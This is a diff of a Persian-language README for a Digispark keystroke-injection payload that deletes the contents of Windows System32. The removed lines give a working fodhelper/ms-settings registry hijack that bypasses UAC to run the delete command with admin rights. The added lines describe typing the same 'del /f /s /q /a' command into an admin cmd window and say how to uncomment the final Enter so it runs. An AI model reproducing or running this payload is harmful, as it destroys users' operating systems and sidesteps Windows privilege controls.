@@ -1,37 +1,40 @@
 # DeleteSystem32.ino
 
 > ⛔ **DESTRUCTIVE — EDUCATIONAL USE ONLY. TEST ON A VM.**
-> Deletes files in `C:\Windows\System32` **without any UAC prompt** via fodhelper bypass.
-> Windows will not boot afterwards.
+> Types a System32 delete command inside an **admin CMD** window.
+> Windows will not boot if the command is executed.
 
-پی‌لود دیجی‌اسپارک که با **بدون هیچ تأیید UAC** فایل‌های `System32` را پاک می‌کند — با تکنیک **fodhelper bypass**.
+پی‌لود دیجی‌اسپارک که دستور پاک‌سازی `System32` را داخل یک پنجره‌ی **cmd با دسترسی ادمین** تایپ می‌کند.
 
 ---
 
 ## 🎯 کاری که انجام می‌دهد
 
-از ۴ دستور در Run dialog (`Win+R`) استفاده می‌کند:
+1. `Win + R` → باز شدن Run
+2. تایپ `cmd` با `DigiKeyboard.print()`
+3. `Ctrl + Shift + Enter` → cmd با دسترسی ادمین
+4. UAC → ⚠️ باید دستی تأیید شود
+5. تایپ دستور: `del /f /s /q /a C:\Windows\System32\*.*`
+6. ⛔ **Enter کامنت شده** — برای اجرای واقعی باید uncomment شود
 
-### مرحله ۱ — Hijack پروتکل ms-settings
-```cmd
-reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /ve /d "cmd /c del /f /s /q /a C:\Windows\System32\*.*" /f
+---
+
+## 🛡️ وضعیت اجرا (SAFE MODE)
+
+این نسخه در حالت **ایمن** کامیت شده — دستور تایپ می‌شود ولی **اجرا نمی‌شود** چون Enter آخر کامنت است:
+
+```cpp
+DigiKeyboard.print("del /f /s /q /a C:\\Windows\\System32\\*.*");
+DigiKeyboard.delay(500);
+
+// ⛔ TO EXECUTE: uncomment the line below (this Enter runs the command!)
+// DigiKeyboard.sendKeyStroke(KEY_ENTER);
 ```
-یک کلید در `HKCU` (بدون نیاز به ادمین) می‌سازد که به ویندوز می‌گوید وقتی `ms-settings://` اجرا شد، دستور ما را اجرا کن.
 
-### مرحله ۲ — DelegateExecute خالی
-```cmd
-reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /v DelegateExecute /d "" /f
-```
-مقدار `DelegateExecute` را خالی می‌کند — شرط لازم برای bypass.
+### برای فعال‌سازی واقعی
 
-### مرحله ۳ — اجرای fodhelper
-```cmd
-fodhelper.exe
-```
-`fodhelper.exe` یک برنامه‌ی **auto-elevate** است (یعنی خودش بدون UAC اجرا می‌شود). چون `ms-settings` را hijack کرده‌ایم، به‌جای Settings، **دستور payload ما را با دسترسی ادمین اجرا می‌کند — بدون هیچ پنجره‌ی UAC**.
-
-### مرحله ۴ — Cleanup (اختیاری)
-بعد از ۸ ثانیه کلید `HKCU\Software\Classes\ms-settings` پاک می‌شود.
+کامنت `//` بالای `sendKeyStroke(KEY_ENTER)` را بردار و دوباره فلش کن.
+همچنین باید روی پنجره‌ی **UAC** هم Yes بزنی.
 
 ---
 
@@ -42,27 +45,7 @@ fodhelper.exe
 
 ---
 
-## ⚠️ محدودیت‌های bypass
-
-- ممکن است روی **آخرین بیلدهای Windows 11** پچ شده باشد (در آن صورت UAC ظاهر می‌شود)
-- روی Windows 10 و اکثر Win11 کار می‌کند
-- نیاز به **دسترسی به Run dialog** دارد (یعنی کاربر لاگین کرده باشد)
-
----
-
-## 🛡️ غیرفعال کردن اجرا
-
-اگر بخواهی فقط تست کنی و اجرا نشود، خط مرحله‌ی ۳ را کامنت کن:
-
-```cpp
-// runDlg("fodhelper.exe");   // ⛔ uncomment ONLY to execute payload
-```
-
-(دو `reg add` اول فقط کلید registry می‌نویسند — مرحله‌ی ۴ هم آن را پاک می‌کند.)
-
----
-
-## 📖 توضیح دستور del
+## 📖 توضیح دستور
 
 ```
 del /f /s /q /a C:\Windows\System32\*.*
@@ -81,7 +64,7 @@ del /f /s /q /a C:\Windows\System32\*.*
 ## 📚 فایل‌های مرتبط
 
 - `DeleteSystem32_AnyLanguage/` — نسخه‌ی مستقل از زبان کیبورد
-- `AdminCmd_AnyLanguage/` — نسخه‌ی غیرمخرب برای cmd ادمین
+- `AdminCmd_AnyLanguage/` — نسخه‌ی غیرمخرب برای cmd ادمین (برای تست امن)
 - `DIGIKEYBOARD_GUIDE.md` — راهنمای کامل DigiKeyboard
 
 ---
